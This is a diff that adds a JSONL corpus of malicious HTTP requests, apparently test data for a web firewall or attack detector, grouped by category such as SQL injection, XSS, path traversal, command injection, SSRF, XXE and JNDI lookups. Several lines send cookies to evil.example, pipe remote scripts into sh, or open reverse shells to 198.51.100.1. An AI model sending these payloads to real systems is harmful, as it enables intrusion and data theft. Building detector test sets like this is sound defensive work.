@@ -1,0 +1,79 @@
+{"id": "sqli-01", "category": "sqli", "method": "GET", "target": "/search?q=1%27%20OR%20%271%27%3D%271"}
+{"id": "sqli-02", "category": "sqli", "method": "GET", "target": "/items?id=1%20UNION%20SELECT%20username,password%20FROM%20users--"}
+{"id": "sqli-03", "category": "sqli", "method": "GET", "target": "/items?id=1;%20DROP%20TABLE%20users--"}
+{"id": "sqli-04", "category": "sqli", "method": "GET", "target": "/login?user=admin%27--&pass=x"}
+{"id": "sqli-05", "category": "sqli", "method": "GET", "target": "/items?id=1%20AND%20SLEEP(5)"}
+{"id": "sqli-06", "category": "sqli", "method": "GET", "target": "/items?id=1%20AND%201%3D(SELECT%20COUNT(*)%20FROM%20information_schema.tables)"}
+{"id": "sqli-07", "category": "sqli", "method": "POST", "target": "/api/login", "body": "{\"username\":\"admin' OR '1'='1\",\"password\":\"x\"}", "content_type": "application/json"}
+{"id": "sqli-08", "category": "sqli", "method": "POST", "target": "/api/search", "body": "q=1%27%20UNION%20ALL%20SELECT%20NULL,NULL,NULL--", "content_type": "application/x-www-form-urlencoded"}
+{"id": "sqli-09", "category": "sqli", "method": "GET", "target": "/items?id=1%2527%2520OR%25201%253D1"}
+{"id": "sqli-10", "category": "sqli", "method": "GET", "target": "/items?id=1/**/UNION/**/SELECT/**/1,2,3"}
+{"id": "sqli-11", "category": "sqli", "method": "GET", "target": "/items?id=1%27%20WAITFOR%20DELAY%20%270:0:5%27--"}
+{"id": "sqli-12", "category": "sqli", "method": "GET", "target": "/items?order=name,(SELECT%20CASE%20WHEN%20(1=1)%20THEN%201%20ELSE%201/0%20END)"}
+{"id": "xss-01", "category": "xss", "method": "GET", "target": "/search?q=%3Cscript%3Ealert(1)%3C/script%3E"}
+{"id": "xss-02", "category": "xss", "method": "GET", "target": "/search?q=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E"}
+{"id": "xss-03", "category": "xss", "method": "GET", "target": "/search?q=%22%3E%3Csvg%20onload%3Dalert(1)%3E"}
+{"id": "xss-04", "category": "xss", "method": "GET", "target": "/profile?name=javascript:alert(document.cookie)"}
+{"id": "xss-05", "category": "xss", "method": "POST", "target": "/comment", "body": "text=%3Cscript%3Edocument.location%3D%27http://evil.example/?c%3D%27%2Bdocument.cookie%3C/script%3E", "content_type": "application/x-www-form-urlencoded"}
+{"id": "xss-06", "category": "xss", "method": "POST", "target": "/api/comment", "body": "{\"text\":\"<iframe src=javascript:alert(1)>\"}", "content_type": "application/json"}
+{"id": "xss-07", "category": "xss", "method": "GET", "target": "/search?q=%253Cscript%253Ealert(1)%253C/script%253E"}
+{"id": "xss-08", "category": "xss", "method": "GET", "target": "/search?q=%3Cbody%20onload%3Dalert(1)%3E"}
+{"id": "xss-09", "category": "xss", "method": "GET", "target": "/search?q=%3Cscript%3Ealert%26%2340%3B1%26%2341%3B%3C/script%3E"}
+{"id": "xss-10", "category": "xss", "method": "GET", "target": "/search?q=%3Ca%20href%3D%22javascript:alert(1)%22%3Eclick%3C/a%3E"}
+{"id": "lfi-01", "category": "path_traversal", "method": "GET", "target": "/download?file=../../../../etc/passwd"}
+{"id": "lfi-02", "category": "path_traversal", "method": "GET", "target": "/download?file=..%2f..%2f..%2f..%2fetc%2fpasswd"}
+{"id": "lfi-03", "category": "path_traversal", "method": "GET", "target": "/download?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fshadow"}
+{"id": "lfi-04", "category": "path_traversal", "method": "GET", "target": "/static/..%252f..%252f..%252fetc/passwd"}
+{"id": "lfi-05", "category": "path_traversal", "method": "GET", "target": "/download?file=....//....//....//etc/passwd"}
+{"id": "lfi-06", "category": "path_traversal", "method": "GET", "target": "/view?page=/etc/passwd"}
+{"id": "lfi-07", "category": "path_traversal", "method": "GET", "target": "/view?page=C:\\windows\\win.ini"}
+{"id": "lfi-08", "category": "path_traversal", "method": "GET", "target": "/view?page=php://filter/convert.base64-encode/resource=index.php"}
+{"id": "lfi-09", "category": "path_traversal", "method": "GET", "target": "/download?file=../../../../proc/self/environ"}
+{"id": "lfi-10", "category": "path_traversal", "method": "GET", "target": "/files/../../../../etc/passwd"}
+{"id": "rce-01", "category": "rce", "method": "GET", "target": "/ping?host=127.0.0.1;cat%20/etc/passwd"}
+{"id": "rce-02", "category": "rce", "method": "GET", "target": "/ping?host=127.0.0.1%20%26%26%20id"}
+{"id": "rce-03", "category": "rce", "method": "GET", "target": "/ping?host=%60whoami%60"}
+{"id": "rce-04", "category": "rce", "method": "GET", "target": "/ping?host=$(curl%20http://evil.example/x.sh%7Csh)"}
+{"id": "rce-05", "category": "rce", "method": "POST", "target": "/api/run", "body": "{\"cmd\":\"; wget http://evil.example/shell.sh -O- | sh\"}", "content_type": "application/json"}
+{"id": "rce-06", "category": "rce", "method": "GET", "target": "/ping?host=127.0.0.1|nc%20-e%20/bin/sh%20198.51.100.1%204444"}
+{"id": "rce-07", "category": "rce", "method": "GET", "target": "/cgi-bin/test?x=%28%29%20%7B%20%3A%3B%7D%3B%20/bin/cat%20/etc/passwd", "headers": {"user-agent": "() { :; }; /bin/cat /etc/passwd"}}
+{"id": "rce-08", "category": "rce", "method": "GET", "target": "/ping?host=127.0.0.1%0aid"}
+{"id": "rce-09", "category": "rce", "method": "GET", "target": "/exec?c=bash%20-i%20%3E%26%20/dev/tcp/198.51.100.1/4444%200%3E%261"}
+{"id": "php-01", "category": "php_injection", "method": "GET", "target": "/index.php?x=<?php%20system($_GET[%27c%27]);%20?>"}
+{"id": "php-02", "category": "php_injection", "method": "GET", "target": "/index.php?x=eval(base64_decode($_POST[%27z%27]))"}
+{"id": "php-03", "category": "php_injection", "method": "POST", "target": "/upload", "body": "<?php system($_GET['cmd']); ?>", "content_type": "text/plain"}
+{"id": "php-04", "category": "php_injection", "method": "GET", "target": "/index.php?page=data://text/plain;base64,PD9waHAgcGhwaW5mbygpOz8%2B"}
+{"id": "rfi-01", "category": "rfi", "method": "GET", "target": "/index.php?page=http://evil.example/shell.txt"}
+{"id": "rfi-02", "category": "rfi", "method": "GET", "target": "/include?file=https://198.51.100.9/x.php?"}
+{"id": "ssrf-01", "category": "ssrf", "method": "GET", "target": "/fetch?url=http://169.254.169.254/latest/meta-data/"}
+{"id": "ssrf-02", "category": "ssrf", "method": "GET", "target": "/fetch?url=http://localhost:22/"}
+{"id": "ssrf-03", "category": "ssrf", "method": "GET", "target": "/fetch?url=file:///etc/passwd"}
+{"id": "ssrf-04", "category": "ssrf", "method": "GET", "target": "/fetch?url=gopher://127.0.0.1:6379/_FLUSHALL"}
+{"id": "java-01", "category": "java", "method": "GET", "target": "/", "headers": {"x-api-version": "${jndi:ldap://198.51.100.1/a}"}}
+{"id": "java-02", "category": "java", "method": "GET", "target": "/search?q=%24%7Bjndi%3Aldap%3A%2F%2F198.51.100.1%2Fa%7D"}
+{"id": "java-03", "category": "java", "method": "GET", "target": "/", "headers": {"user-agent": "${jndi:rmi://198.51.100.1:1099/x}"}}
+{"id": "java-04", "category": "java", "method": "POST", "target": "/api/x", "body": "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di", "content_type": "application/x-www-form-urlencoded"}
+{"id": "java-05", "category": "java", "method": "GET", "target": "/search?q=java.lang.Runtime.getRuntime().exec(%27id%27)"}
+{"id": "xxe-01", "category": "xxe", "method": "POST", "target": "/api/xml", "body": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>", "content_type": "application/xml"}
+{"id": "xxe-02", "category": "xxe", "method": "POST", "target": "/api/xml", "body": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % d SYSTEM \"http://198.51.100.1/e.dtd\"> %d;]><r/>", "content_type": "application/xml"}
+{"id": "proto-01", "category": "protocol", "method": "GET", "target": "/search?q=a%0d%0aSet-Cookie:%20admin=1"}
+{"id": "proto-02", "category": "protocol", "method": "GET", "target": "/", "headers": {"user-agent": "sqlmap/1.7.2#stable (https://sqlmap.org)"}}
+{"id": "proto-03", "category": "protocol", "method": "GET", "target": "/", "headers": {"user-agent": "Nikto/2.5.0"}}
+{"id": "proto-04", "category": "protocol", "method": "GET", "target": "/", "headers": {"user-agent": "masscan/1.3 (https://github.com/robertdavidgraham/masscan)"}}
+{"id": "proto-05", "category": "protocol", "method": "GET", "target": "/index.php?x=1%00.jpg"}
+{"id": "proto-06", "category": "protocol", "method": "GET", "target": "/redirect?to=%0d%0aLocation:%20http://evil.example"}
+{"id": "proto-07", "category": "protocol", "method": "GET", "target": "/", "headers": {"content-type": "multipart/form-data; boundary=x; boundary=y"}}
+{"id": "proto-08", "category": "protocol", "method": "GET", "target": "/admin/.git/config"}
+{"id": "proto-09", "category": "protocol", "method": "GET", "target": "/.env"}
+{"id": "proto-10", "category": "protocol", "method": "GET", "target": "/wp-config.php.bak"}
+{"id": "nosql-01", "category": "nosqli", "method": "POST", "target": "/api/login", "body": "{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}", "content_type": "application/json"}
+{"id": "nosql-02", "category": "nosqli", "method": "GET", "target": "/api/users?filter[$where]=sleep(5000)"}
+{"id": "ldap-01", "category": "ldapi", "method": "GET", "target": "/search?user=*)(uid=*))(|(uid=*"}
+{"id": "ssti-01", "category": "template_injection", "method": "GET", "target": "/hello?name=%7B%7B7*7%7D%7D"}
+{"id": "ssti-02", "category": "template_injection", "method": "GET", "target": "/hello?name=%24%7B7*7%7D"}
+{"id": "ssti-03", "category": "template_injection", "method": "GET", "target": "/hello?name=%7B%7Bconfig.__class__.__init__.__globals__%7D%7D"}
+{"id": "proto-pollution-01", "category": "prototype_pollution", "method": "POST", "target": "/api/merge", "body": "{\"__proto__\":{\"admin\":true}}", "content_type": "application/json"}
+{"id": "lfi-11", "category": "path_traversal", "method": "GET", "target": "/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Findex.php/sample-page/embed"}
+{"id": "lfi-12", "category": "path_traversal", "method": "GET", "target": "/..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5Cwp-content/uploads/2020/04/photo-300x200.jpg"}
+{"id": "lfi-13", "category": "path_traversal", "method": "GET", "target": "/%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C..%5C/index.php/archive"}
+{"id": "lfi-14", "category": "path_traversal", "method": "GET", "target": "/%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F/wp-content/themes/site/assets/js/app.min.js?ver=1.2"}
